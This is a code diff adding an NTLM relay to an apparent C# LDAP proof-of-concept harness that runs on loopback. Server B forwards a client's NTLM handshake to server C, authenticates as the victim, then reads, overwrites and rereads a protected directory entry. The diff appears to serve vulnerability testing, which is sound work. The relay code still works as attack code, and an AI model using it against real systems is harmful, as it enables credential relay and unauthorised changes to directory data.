@@ -196,6 +196,14 @@ internal static class Program
             referralHost: "127.0.0.1", listenPort: 0, bindAddress: bBindAddress,
             requireSyntheticBind: false, serveProtected: false,
             expectedNtlmUser: spec.NtlmUser, expectedNtlmPassword: SyntheticPassword);
+        using MiniLdapServer? serverC = spec.Relay ? new MiniLdapServer(
+            isPrimary: true, tls: false, cert: null, events: events,
+            referralPort: 0, returnReference: false, referralResult: false, referralLdaps: false,
+            referralHost: "127.0.0.1", listenPort: 0, bindAddress: IPAddress.Loopback,
+            requireSyntheticBind: false, serveProtected: true,
+            expectedNtlmUser: spec.NtlmUser, expectedNtlmPassword: SyntheticPassword,
+            roleName: "C") : null;
+        if (serverC != null) serverB.SetRelayTarget("127.0.0.1", serverC.Port);
         using MiniLdapServer serverA = new MiniLdapServer(
             isPrimary: true, tls: tlsPrimary, cert: primaryCert, events: events,
             referralPort: serverB.Port, returnReference: !spec.NoReferral, referralResult: spec.ReferralResult10, referralLdaps: refLdaps,
@@ -232,6 +240,7 @@ internal static class Program
         client["credentialMode"] = spec.CurrentUser ? "current-user" : spec.Auth == AuthKind.Basic ? "explicit-dn-password" : "explicit-negotiate-credential";
         client["referralHostSpec"] = spec.ReferralHost;
         client["callbackModeSpec"] = spec.CallbackMode;
+        client["relayEnabled"] = spec.Relay;
 
         Thread.Sleep(700);
         List<Dictionary<string, object?>> allEvents = events.ToList();
@@ -249,6 +258,10 @@ internal static class Program
         List<Dictionary<string, object?>> aBinds = EventsFor("A", "bind");
         List<Dictionary<string, object?>> aType3 = aBinds.Where(e => (int?)e.GetValueOrDefault("ntlmType") == 3).ToList();
         List<Dictionary<string, object?>> aNtlmBinds = aBinds.Where(e => e.GetValueOrDefault("ntlmType") != null).ToList();
+        List<Dictionary<string, object?>> cBinds = EventsFor("C", "bind");
+        List<Dictionary<string, object?>> cType3 = cBinds.Where(e => (int?)e.GetValueOrDefault("ntlmType") == 3).ToList();
+        List<Dictionary<string, object?>> cModifies = EventsFor("C", "modify");
+        List<Dictionary<string, object?>> bRelayBinds = bBinds.Where(e => (bool?)e.GetValueOrDefault("relay") == true).ToList();
 
         var summary = new Dictionary<string, object?>
         {
@@ -283,6 +296,23 @@ internal static class Program
             ["bNtlmV2VerifiedWithSynthetic"] = bType3.Any(e => (bool?)e["ntlmV2VerifiedWithSynthetic"] == true),
             ["bSearchRequests"] = EventsFor("B", "search").Count,
             ["bEntryReturnedToClient"] = client.TryGetValue("entryDns", out object? ed) && ed is string[] arr && arr.Any(s => s.Contains("from-B", StringComparison.Ordinal)),
+            ["relayRequested"] = spec.Relay,
+            ["cAcceptedConnection"] = EventsFor("C", "accept").Count > 0,
+            ["cBindKinds"] = cBinds.Select(e => (string?)e.GetValueOrDefault("bindKind") ?? "other").ToArray(),
+            ["cReceivedNtlm"] = cBinds.Any(e => e.GetValueOrDefault("ntlmType") != null),
+            ["cReceivedNtlmType3"] = cType3.Count,
+            ["cNtlmUser"] = cType3.Select(e => (string?)e.GetValueOrDefault("ntlmUser")).FirstOrDefault(u => !string.IsNullOrEmpty(u)),
+            ["cNtlmDomain"] = cType3.Select(e => (string?)e.GetValueOrDefault("ntlmDomain")).FirstOrDefault(u => !string.IsNullOrEmpty(u)),
+            ["cNtlmV2VerifiedWithSynthetic"] = cType3.Any(e => (bool?)e.GetValueOrDefault("ntlmV2VerifiedWithSynthetic") == true),
+            ["cModifyCount"] = cModifies.Count,
+            ["cModifySuccessCount"] = cModifies.Count(e => (int?)e.GetValueOrDefault("resultCode") == 0),
+            ["cProtectedValue"] = serverC?.ProtectedValue,
+            ["bRelayBindCount"] = bRelayBinds.Count,
+            ["bRelayAuthenticated"] = bRelayBinds.Any(e => (bool?)e.GetValueOrDefault("relayAuthenticated") == true),
+            ["bRelayProtectedEntryFound"] = bRelayBinds.Any(e => (bool?)e.GetValueOrDefault("relayProtectedEntryFound") == true),
+            ["bRelayProtectedDescription"] = bRelayBinds.Select(e => (string?)e.GetValueOrDefault("relayProtectedDescription")).FirstOrDefault(x => !string.IsNullOrEmpty(x)),
+            ["bRelayProtectedModifyResultCode"] = bRelayBinds.Select(e => (object?)e.GetValueOrDefault("relayProtectedModifyResultCode")).FirstOrDefault(),
+            ["bRelayProtectedReadbackDescription"] = bRelayBinds.Select(e => (string?)e.GetValueOrDefault("relayProtectedReadbackDescription")).FirstOrDefault(x => !string.IsNullOrEmpty(x)),
         };
 
         var environment = EnvironmentInfo();
@@ -999,12 +1029,18 @@ internal sealed class MiniLdapServer : IDisposable
     private readonly bool _serveProtected;
     private readonly string _expectedNtlmUser;
     private readonly string _expectedNtlmPassword;
+    private readonly string? _roleName;
+    private string? _relayHost;
+    private int _relayPort;
+    private string _protectedValue = "v4e302-protected-record-value";
 
     public int Port { get; }
+    public string ProtectedValue => _protectedValue;
+    public void SetRelayTarget(string host, int port) { _relayHost = host; _relayPort = port; }
 
     public MiniLdapServer(bool isPrimary, bool tls, X509Certificate2? cert, ConcurrentQueue<Dictionary<string, object?>> events, int referralPort, bool returnReference, bool referralResult, bool referralLdaps,
         string referralHost = "127.0.0.1", int listenPort = 0, IPAddress? bindAddress = null, bool requireSyntheticBind = false, bool serveProtected = false,
-        string expectedNtlmUser = "", string expectedNtlmPassword = "")
+        string expectedNtlmUser = "", string expectedNtlmPassword = "", string? roleName = null)
     {
         _isPrimary = isPrimary;
         _tls = tls;
@@ -1019,13 +1055,14 @@ internal sealed class MiniLdapServer : IDisposable
         _serveProtected = serveProtected;
         _expectedNtlmUser = expectedNtlmUser;
         _expectedNtlmPassword = expectedNtlmPassword;
+        _roleName = roleName;
         _listener = new TcpListener(bindAddress ?? IPAddress.Loopback, listenPort);
         _listener.Start();
         Port = ((IPEndPoint)_listener.LocalEndpoint).Port;
         _ = Task.Run(AcceptLoopAsync);
     }
 
-    private string Role => _isPrimary ? "A" : "B";
+    private string Role => _roleName ?? (_isPrimary ? "A" : "B");
 
     private void Record(string evt, Dictionary<string, object?>? fields = null)
     {
@@ -1060,6 +1097,8 @@ internal sealed class MiniLdapServer : IDisposable
 
     private async Task HandleClientAsync(TcpClient client)
     {
+        TcpClient? relayTcp = null;
+        Stream? relayStream = null;
         try
         {
             Stream stream = client.GetStream();
@@ -1078,6 +1117,7 @@ internal sealed class MiniLdapServer : IDisposable
 
             Record("accept", new Dictionary<string, object?> { ["tls"] = _tls });
             bool syntheticBind = false;
+            bool ntlmAuthenticated = false;
             byte[]? ntlmChallenge = null;
 
             while (!_cts.IsCancellationRequested)
@@ -1147,6 +1187,7 @@ internal sealed class MiniLdapServer : IDisposable
                                     sFields["ntlmV2VerifyDetail"] = detail;
                                 }
                                 sFields["ntlmV2VerifiedWithSynthetic"] = verified;
+                                if (verified) ntlmAuthenticated = true;
                                 Record("bind", sFields);
                                 WriteAll(stream, Message(messageId, OpSicilyBindResponse(0, Array.Empty<byte>(), "")));
                             }
@@ -1186,16 +1227,56 @@ internal sealed class MiniLdapServer : IDisposable
                                 if (Ntlm.HasSignature(token, 1))
                                 {
                                     uint cflags = Ntlm.Type1Flags(token);
-                                    byte[] challenge = RandomNumberGenerator.GetBytes(8);
-                                    ntlmChallenge = challenge;
-                                    byte[] type2 = Ntlm.BuildType2(cflags, challenge, "SRV-E302", "EXAMPLE", "srv-e302.example.test", "example.test");
                                     saslFields["ntlmType"] = 1;
                                     saslFields["ntlmFlags"] = "0x" + cflags.ToString("x8");
-                                    saslFields["challengeSha256"] = Convert.ToHexString(SHA256.HashData(challenge)).ToLowerInvariant();
-                                    saslFields["type2Length"] = type2.Length;
-                                    saslFields["type2Sha256"] = Convert.ToHexString(SHA256.HashData(type2)).ToLowerInvariant();
-                                    Record("bind", saslFields);
-                                    WriteAll(stream, Message(messageId, OpSaslBindResponse(14, type2)));
+                                    if (_relayHost != null && _relayPort > 0)
+                                    {
+                                        try
+                                        {
+                                            if (relayTcp == null)
+                                            {
+                                                relayTcp = new TcpClient();
+                                                relayTcp.ReceiveTimeout = 5000;
+                                                relayTcp.SendTimeout = 5000;
+                                                relayTcp.Connect(_relayHost, _relayPort);
+                                                relayStream = relayTcp.GetStream();
+                                            }
+                                            WriteAll(relayStream, Message(1, BuildSaslBindOp("GSS-SPNEGO", token)));
+                                            if (ReadBindResponse(relayStream, out int relayRc, out byte[] relayCreds) && relayRc == 14 && relayCreds.Length > 0)
+                                            {
+                                                saslFields["relay"] = true;
+                                                saslFields["relayTarget"] = _relayHost + ":" + _relayPort;
+                                                saslFields["relayBindResultCode"] = relayRc;
+                                                saslFields["relayServerCredsLength"] = relayCreds.Length;
+                                                Record("bind", saslFields);
+                                                WriteAll(stream, Message(messageId, OpSaslBindResponse(14, relayCreds)));
+                                            }
+                                            else
+                                            {
+                                                saslFields["relay"] = true;
+                                                saslFields["relayFailed"] = true;
+                                                Record("bind", saslFields);
+                                                WriteAll(stream, Message(messageId, OpBindResponse(49)));
+                                            }
+                                        }
+                                        catch (Exception ex)
+                                        {
+                                            saslFields["relayError"] = ex.GetType().Name + ": " + ex.Message;
+                                            Record("bind", saslFields);
+                                            WriteAll(stream, Message(messageId, OpBindResponse(49)));
+                                        }
+                                    }
+                                    else
+                                    {
+                                        byte[] challenge = RandomNumberGenerator.GetBytes(8);
+                                        ntlmChallenge = challenge;
+                                        byte[] type2 = Ntlm.BuildType2(cflags, challenge, "SRV-E302", "EXAMPLE", "srv-e302.example.test", "example.test");
+                                        saslFields["challengeSha256"] = Convert.ToHexString(SHA256.HashData(challenge)).ToLowerInvariant();
+                                        saslFields["type2Length"] = type2.Length;
+                                        saslFields["type2Sha256"] = Convert.ToHexString(SHA256.HashData(type2)).ToLowerInvariant();
+                                        Record("bind", saslFields);
+                                        WriteAll(stream, Message(messageId, OpSaslBindResponse(14, type2)));
+                                    }
                                 }
                                 else if (Ntlm.HasSignature(token, 3))
                                 {
@@ -1210,16 +1291,57 @@ internal sealed class MiniLdapServer : IDisposable
                                     saslFields["ntlmNtResponseSha256"] = t3.NtResponse.Length > 0 ? Convert.ToHexString(SHA256.HashData(t3.NtResponse)).ToLowerInvariant() : null;
                                     saslFields["ntlmNtResponseBase64"] = t3.NtResponse.Length > 0 ? Convert.ToBase64String(t3.NtResponse) : null;
                                     saslFields["ntlmChallengeHex"] = ntlmChallenge != null ? Convert.ToHexString(ntlmChallenge).ToLowerInvariant() : null;
-                                    bool verified = false;
-                                    if (ntlmChallenge != null && t3.HasNtlmV2 && _expectedNtlmPassword.Length > 0
-                                        && string.Equals(t3.User, _expectedNtlmUser, StringComparison.OrdinalIgnoreCase))
+                                    if (relayStream != null)
                                     {
-                                        verified = Ntlm.VerifyNtlmV2(t3.NtResponse, ntlmChallenge, t3.User, t3.Domain, _expectedNtlmPassword, out string detail);
-                                        saslFields["ntlmV2VerifyDetail"] = detail;
+                                        try
+                                        {
+                                            saslFields["relay"] = true;
+                                            WriteAll(relayStream, Message(2, BuildSaslBindOp("GSS-SPNEGO", token)));
+                                            if (ReadBindResponse(relayStream, out int relayRc, out _))
+                                            {
+                                                saslFields["relayBindResultCode"] = relayRc;
+                                                if (relayRc == 0)
+                                                {
+                                                    saslFields["relayAuthenticated"] = true;
+                                                    Dictionary<string, object?> ops = RelayProtectedOps(relayStream);
+                                                    foreach (KeyValuePair<string, object?> kv in ops) saslFields[kv.Key] = kv.Value;
+                                                    Record("bind", saslFields);
+                                                    WriteAll(stream, Message(messageId, OpSaslBindResponse(0, Array.Empty<byte>())));
+                                                }
+                                                else
+                                                {
+                                                    Record("bind", saslFields);
+                                                    WriteAll(stream, Message(messageId, OpBindResponse(49)));
+                                                }
+                                            }
+                                            else
+                                            {
+                                                saslFields["relayFailed"] = true;
+                                                Record("bind", saslFields);
+                                                WriteAll(stream, Message(messageId, OpBindResponse(49)));
+                                            }
+                                        }
+                                        catch (Exception ex)
+                                        {
+                                            saslFields["relayError"] = ex.GetType().Name + ": " + ex.Message;
+                                            Record("bind", saslFields);
+                                            WriteAll(stream, Message(messageId, OpBindResponse(49)));
+                                        }
                                     }
-                                    saslFields["ntlmV2VerifiedWithSynthetic"] = verified;
-                                    Record("bind", saslFields);
-                                    WriteAll(stream, Message(messageId, OpSaslBindResponse(0, Array.Empty<byte>())));
+                                    else
+                                    {
+                                        bool verified = false;
+                                        if (ntlmChallenge != null && t3.HasNtlmV2 && _expectedNtlmPassword.Length > 0
+                                            && string.Equals(t3.User, _expectedNtlmUser, StringComparison.OrdinalIgnoreCase))
+                                        {
+                                            verified = Ntlm.VerifyNtlmV2(t3.NtResponse, ntlmChallenge, t3.User, t3.Domain, _expectedNtlmPassword, out string detail);
+                                            saslFields["ntlmV2VerifyDetail"] = detail;
+                                        }
+                                        saslFields["ntlmV2VerifiedWithSynthetic"] = verified;
+                                        if (verified) ntlmAuthenticated = true;
+                                        Record("bind", saslFields);
+                                        WriteAll(stream, Message(messageId, OpSaslBindResponse(0, Array.Empty<byte>())));
+                                    }
                                 }
                                 else
                                 {
@@ -1291,9 +1413,9 @@ internal sealed class MiniLdapServer : IDisposable
                         }
                         if (sendProtected)
                         {
-                            if (syntheticBind)
+                            if (syntheticBind || ntlmAuthenticated)
                             {
-                                WriteAll(stream, Message(messageId, OpSearchResultEntry("cn=protected-service-data," + Program.ReferralBaseDn, "protected-service-data", "v4e202-protected-record-value")));
+                                WriteAll(stream, Message(messageId, OpSearchResultEntry("cn=protected-service-data," + Program.ReferralBaseDn, "protected-service-data", _protectedValue)));
                                 WriteAll(stream, Message(messageId, OpResult(0x65, 0)));
                             }
                             else
@@ -1334,6 +1456,29 @@ internal sealed class MiniLdapServer : IDisposable
                         }
                         break;
                     }
+                    case 0x66: // ModifyRequest
+                    {
+                        ParseModify(opContent, out string targetDn, out string attrType, out string attrValue);
+                        bool authorized = syntheticBind || ntlmAuthenticated;
+                        int modifyRc = 50;
+                        if (authorized && targetDn.StartsWith("cn=protected-service-data", StringComparison.OrdinalIgnoreCase)
+                            && attrType.Equals("description", StringComparison.OrdinalIgnoreCase))
+                        {
+                            _protectedValue = attrValue;
+                            modifyRc = 0;
+                        }
+                        Record("modify", new Dictionary<string, object?>
+                        {
+                            ["messageId"] = messageId,
+                            ["dn"] = targetDn,
+                            ["attribute"] = attrType,
+                            ["newValue"] = attrValue,
+                            ["authenticated"] = authorized,
+                            ["resultCode"] = modifyRc,
+                        });
+                        WriteAll(stream, Message(messageId, OpResult(0x67, modifyRc)));
+                        break;
+                    }
                     case 0x42: // UnbindRequest
                         Record("unbind", new Dictionary<string, object?> { ["messageId"] = messageId });
                         return;
@@ -1350,6 +1495,8 @@ internal sealed class MiniLdapServer : IDisposable
         finally
         {
             if (Environment.GetEnvironmentVariable("V4E302_DEBUG") == "1") Console.Error.WriteLine("[" + DateTime.UtcNow.ToString("HH:mm:ss.fff") + "] " + Role + " connection handler finished");
+            try { relayStream?.Dispose(); } catch { }
+            try { relayTcp?.Dispose(); } catch { }
             try { client.Dispose(); } catch { }
         }
     }
@@ -1438,6 +1585,150 @@ internal sealed class MiniLdapServer : IDisposable
         int v = 0;
         for (int i = 0; i < bigEndian.Length; i++) v = (v << 8) | bigEndian[i];
         return v;
+    }
+
+    private static byte[] BuildSaslBindOp(string mechanism, byte[] token) =>
+        Tlv(0x60, Tlv(0x02, new byte[] { 3 }), Tlv(0x04, Array.Empty<byte>()),
+            Tlv(0xA3, Tlv(0x04, Encoding.UTF8.GetBytes(mechanism)), Tlv(0x04, token)));
+
+    private static byte[] BuildSearchRequestOp(string baseDn, params string[] attributes)
+    {
+        var attrParts = new List<byte[]>();
+        foreach (string a in attributes) attrParts.Add(Octet(a));
+        byte[] filter = Tlv(0x87, Encoding.UTF8.GetBytes("objectClass"));
+        return Tlv(0x63,
+            Octet(baseDn),
+            Tlv(0x0A, new byte[] { 0 }),
+            Tlv(0x0A, new byte[] { 0 }),
+            Tlv(0x02, new byte[] { 0 }),
+            Tlv(0x02, new byte[] { 0 }),
+            Tlv(0x01, new byte[] { 0 }),
+            filter,
+            Tlv(0x30, attrParts.ToArray()));
+    }
+
+    private static byte[] BuildModifyRequestOp(string dn, string attr, string value) =>
+        Tlv(0x66, Octet(dn), Tlv(0x30, Tlv(0x30, Tlv(0x0A, new byte[] { 2 }), Tlv(0x30, Octet(attr), Tlv(0x31, Octet(value))))));
+
+    private static bool TryReadLdapMessage(Stream s, out int messageId, out byte opTag, out byte[] opContent)
+    {
+        messageId = 0;
+        opTag = 0;
+        opContent = Array.Empty<byte>();
+        if (!TryReadTlv(s, out byte tag, out byte[] message) || tag != 0x30) return false;
+        int pos = 0;
+        if (!TakeTlv(message, ref pos, out byte idTag, out byte[] idVal) || idTag != 0x02) return false;
+        messageId = DecodeInt(idVal);
+        if (!TakeTlv(message, ref pos, out opTag, out opContent)) return false;
+        return true;
+    }
+
+    private static bool ReadBindResponse(Stream s, out int resultCode, out byte[] serverSaslCreds)
+    {
+        resultCode = -1;
+        serverSaslCreds = Array.Empty<byte>();
+        if (!TryReadLdapMessage(s, out _, out byte opTag, out byte[] opContent) || opTag != 0x61) return false;
+        int pos = 0;
+        if (!TakeTlv(opContent, ref pos, out byte rcTag, out byte[] rcVal) || rcTag != 0x0A) return false;
+        resultCode = DecodeInt(rcVal);
+        while (TakeTlv(opContent, ref pos, out byte t, out byte[] v))
+        {
+            if (t == 0x87) serverSaslCreds = v;
+        }
+        return true;
+    }
+
+    private static int ParseResultCode(byte[] content)
+    {
+        int pos = 0;
+        if (TakeTlv(content, ref pos, out byte rcTag, out byte[] rcVal) && rcTag == 0x0A) return DecodeInt(rcVal);
+        return -1;
+    }
+
+    private static string? ParseSearchEntryDescription(byte[] content)
+    {
+        int pos = 0;
+        if (!TakeTlv(content, ref pos, out _, out _)) return null;
+        if (!TakeTlv(content, ref pos, out byte attrsTag, out byte[] attrsContent) || attrsTag != 0x30) return null;
+        int ap = 0;
+        while (TakeTlv(attrsContent, ref ap, out byte attrTag, out byte[] attrContent))
+        {
+            if (attrTag != 0x30) continue;
+            int p = 0;
+            if (!TakeTlv(attrContent, ref p, out _, out byte[] typeVal)) continue;
+            string type = Encoding.UTF8.GetString(typeVal);
+            if (!TakeTlv(attrContent, ref p, out _, out byte[] setContent)) continue;
+            if (type.Equals("description", StringComparison.OrdinalIgnoreCase))
+            {
+                int vp = 0;
+                if (TakeTlv(setContent, ref vp, out _, out byte[] val)) return Encoding.UTF8.GetString(val);
+            }
+        }
+        return null;
+    }
+
+    private static void ParseModify(byte[] content, out string dn, out string attrType, out string attrValue)
+    {
+        dn = "";
+        attrType = "";
+        attrValue = "";
+        int p = 0;
+        if (TakeTlv(content, ref p, out _, out byte[] dnVal)) dn = Encoding.UTF8.GetString(dnVal);
+        if (!TakeTlv(content, ref p, out _, out byte[] changes)) return;
+        int cp = 0;
+        if (!TakeTlv(changes, ref cp, out _, out byte[] change)) return;
+        int chp = 0;
+        TakeTlv(change, ref chp, out _, out _); // operation
+        if (!TakeTlv(change, ref chp, out _, out byte[] mod)) return;
+        int mp = 0;
+        if (TakeTlv(mod, ref mp, out _, out byte[] type)) attrType = Encoding.UTF8.GetString(type);
+        if (TakeTlv(mod, ref mp, out _, out byte[] set))
+        {
+            int sp = 0;
+            if (TakeTlv(set, ref sp, out _, out byte[] val)) attrValue = Encoding.UTF8.GetString(val);
+        }
+    }
+
+    private Dictionary<string, object?> RelayProtectedOps(Stream relayStream)
+    {
+        var r = new Dictionary<string, object?>();
+        string protectedDn = "cn=protected-service-data,dc=example,dc=com";
+
+        (bool found, string? desc, int rc) RelaySearch(int searchMessageId)
+        {
+            WriteAll(relayStream, Message(searchMessageId, BuildSearchRequestOp(protectedDn, "description")));
+            bool found = false;
+            string? desc = null;
+            int rc = -1;
+            for (int i = 0; i < 8; i++)
+            {
+                if (!TryReadLdapMessage(relayStream, out _, out byte opTag, out byte[] content)) break;
+                if (opTag == 0x64) { found = true; desc = ParseSearchEntryDescription(content); }
+                else if (opTag == 0x65) { rc = ParseResultCode(content); break; }
+            }
+            return (found, desc, rc);
+        }
+
+        var before = RelaySearch(3);
+        r["relayProtectedEntryFound"] = before.found;
+        r["relayProtectedDescription"] = before.desc;
+        r["relayProtectedSearchResultCode"] = before.rc;
+
+        string newValue = "v4e302-relay-protected-write-" + DateTime.UtcNow.ToString("HHmmss");
+        WriteAll(relayStream, Message(4, BuildModifyRequestOp(protectedDn, "description", newValue)));
+        int modRc = -1;
+        if (TryReadLdapMessage(relayStream, out _, out byte modTag, out byte[] modContent) && modTag == 0x67)
+        {
+            modRc = ParseResultCode(modContent);
+        }
+        r["relayProtectedModifyResultCode"] = modRc;
+        r["relayProtectedModifyValue"] = newValue;
+
+        var after = RelaySearch(5);
+        r["relayProtectedReadbackFound"] = after.found;
+        r["relayProtectedReadbackDescription"] = after.desc;
+        r["relayProtectedReadbackResultCode"] = after.rc;
+        return r;
     }
 
     private static void ParseBind(byte[] content, out string dn, out byte[] password, out int authTag, out string? saslMechanism, out byte[] saslCredentials, out byte[] authValue)
